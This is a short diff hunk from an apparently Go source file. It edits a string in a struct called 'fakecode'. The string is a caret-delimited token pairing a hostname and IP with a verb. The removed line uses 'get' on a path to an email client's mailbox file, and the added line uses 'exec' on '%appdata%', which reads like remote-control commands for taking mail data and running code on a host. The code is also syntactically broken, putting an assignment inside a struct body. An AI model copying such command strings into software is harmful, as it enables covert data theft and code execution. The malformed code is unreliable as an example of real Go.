@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,get`D:\_Temp\MailMaster\account\15101627495@163.com\in.mbox`^^_^^"  
+    string +="^^_^^`DESKTOP-571C7NI_192.168.1.103,exec`%appdata%`^^_^^"  
 
 
 
